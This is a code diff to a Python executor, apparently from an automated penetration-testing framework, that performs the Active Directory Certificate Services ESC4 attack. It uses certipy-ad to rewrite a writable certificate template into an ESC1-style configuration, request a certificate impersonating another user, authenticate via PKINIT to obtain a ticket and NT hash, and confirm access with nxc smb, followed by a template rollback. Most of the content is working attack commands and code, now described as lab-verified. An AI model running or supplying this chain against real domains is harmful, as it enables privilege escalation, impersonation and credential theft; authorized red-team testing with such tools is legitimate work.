@@ -3,7 +3,7 @@
 The Certipy 5 command first saves the original configuration and applies its
 ESC1 default. Rollback writes the saved JSON and independently saves a fresh
 snapshot; equality of the two snapshots verifies restoration. Certificate key
-material is removed separately. This path is recipe-known, not GOAD-proven.
+material is removed separately. GOAD proved the full path on 2026-11-29.
 """
 from __future__ import annotations
 
@@ -27,13 +27,15 @@ class ADCSESC4Executor(ADCSRequestExecutor):
     """ESC4: writable certificate-template ACL -> push ESC1-style config -> enroll -> RESTORE."""
 
     technique = "ADCS-ESC4"
+    verified_recipe = True
     template_default = "ESC4"
     template_description = ("The certificate template whose PKI configuration will be "
                             "rewritten (an ESC4 writable-ACL template).")
-    recipe_ref = ("UNVERIFIED ADCS-ESC4: certipy-ad template -template <T> "
-                  "-write-default-configuration -save-configuration <original.json> "
-                  "-force ; certipy-ad req "
-                  "-template <T> -upn <impersonate> -> auth (PKINIT) -> nxc smb -k ; "
+    recipe_ref = ("GOAD-verified ADCS-ESC4: certipy-ad template -template <T> "
+                  "-save-configuration <original.json> ; certipy-ad template "
+                  "-write-default-configuration -no-save -force ; certipy-ad req "
+                  "-template <T> -upn <impersonate> -> auth (PKINIT) "
+                  "-> nxc smb --use-kcache ; "
                   "ROLLBACK certipy-ad template -write-configuration <original.json> "
                   "+ compare fresh snapshot with original + destroy "
                   "issued key material")
@@ -44,13 +46,15 @@ class ADCSESC4Executor(ADCSRequestExecutor):
         scheme = f" -ldap-scheme {v['ldap_scheme']}" if v.get("ldap_scheme") else ""
         return [
             f"certipy-ad template -u <op>@{ctx.config.domain} -p *** -template "
-            f"{v['template']} -write-default-configuration -save-configuration "
-            "<original.json> -force   (push ESC1-style config; save original)",
+            f"{v['template']} -save-configuration <original.json>   (save original)",
+            f"certipy-ad template -u <op>@{ctx.config.domain} -p *** -template "
+            f"{v['template']} -write-default-configuration -no-save -force "
+            "(push ESC1-style config)",
             f"certipy-ad req -u <op>@{ctx.config.domain} -p *** -dc-ip {dc} -ca {v['ca']} "
             f"-template {v['template']} -upn {v['impersonate']}@{ctx.config.domain} "
             f"-target {v['ca_host']}{scheme}   (issue cert -> pfx + serial)",
             f"certipy-ad auth -pfx *** -dc-ip {dc}   (PKINIT -> TGT + NT hash)",
-            f"nxc smb {v['target_host']} -k   (ticket-backed access = proof)",
+            f"nxc smb {v['target_host']} --use-kcache   (ticket-backed access = proof)",
             "ROLLBACK: certipy-ad template -write-configuration <original.json> "
             "+ compare fresh snapshot with saved original "
             "+ destroy issued key material",
@@ -101,9 +105,26 @@ class ADCSESC4Executor(ADCSRequestExecutor):
         if config_path.exists() or verify_path.exists():
             errors.append("template_snapshot_path_exists")
             return finish_artifact(steps, gate, mutation, None, False, errors)
+        # Certipy 5.1 saves twice when -save-configuration and a write are
+        # combined, then prompts on the second save even with -force. Snapshot
+        # separately and use -no-save for the actual write. Keep filenames
+        # relative to cwd: Certipy sanitizes absolute output paths.
+        snapshot_argv = ["certipy-ad", "template", *op_auth, "-dc-ip", dc,
+                         "-template", template, "-save-configuration",
+                         config_path.name]
+        res = ctx.runner.run(snapshot_argv, timeout=cfg.tool_timeout_s,
+                             cwd=str(out_dir))
+        snapshot_ok = (res.returncode == 0 and config_path.is_file()
+                       and "Wrote current configuration" in
+                       ((res.stdout or "") + (res.stderr or "")))
+        record("template_snapshot", snapshot_argv, res, snapshot_ok)
+        if not snapshot_ok:
+            errors.append("template_snapshot_failed")
+            return finish_artifact(steps, gate, mutation, None, False, errors)
+
         push_argv = ["certipy-ad", "template", *op_auth, "-dc-ip", dc,
                     "-template", template, "-write-default-configuration",
-                    "-save-configuration", str(config_path), "-force"]
+                    "-no-save", "-force"]
         # Register BEFORE the write: the template-restore obligation AND the
         # key-material snapshot (a cert is issued next) share ONE obligation dict,
         # mirroring ESC1's own single pending-teardown-updated-in-place pattern.
@@ -157,7 +178,8 @@ class ADCSESC4Executor(ADCSRequestExecutor):
         # 4) ticket-backed access = the terminal proof --------------------------------
         nxc_ok = False
         if auth_ok:
-            nxc_argv = ["nxc", "smb", target_host, "-k", *netresolve.nxc_kerberos_flags(cfg)]
+            nxc_argv = ["nxc", "smb", target_host, "--use-kcache",
+                        *netresolve.nxc_kerberos_flags(cfg)]
             res = ctx.runner.run(nxc_argv, timeout=cfg.tool_timeout_s,
                                  env={"KRB5CCNAME": ccache} if ccache else None,
                                  cwd=str(out_dir))
@@ -250,8 +272,10 @@ class ADCSESC4Executor(ADCSRequestExecutor):
                                 returncode=res.returncode,
                                 note="template restored" if restore_ok else "restore failed"))
         verify_argv = ["certipy-ad", "template", *op_auth, "-dc-ip", cfg.dc_ip,
-                       "-template", template, "-save-configuration", verify_path]
-        res = ctx.runner.run(verify_argv, timeout=cfg.tool_timeout_s)
+                       "-template", template, "-save-configuration",
+                       Path(verify_path).name]
+        res = ctx.runner.run(verify_argv, timeout=cfg.tool_timeout_s,
+                             cwd=str(Path(verify_path).parent))
         try:
             original = json.loads(Path(config_path).read_text())
             restored = json.loads(Path(verify_path).read_text())
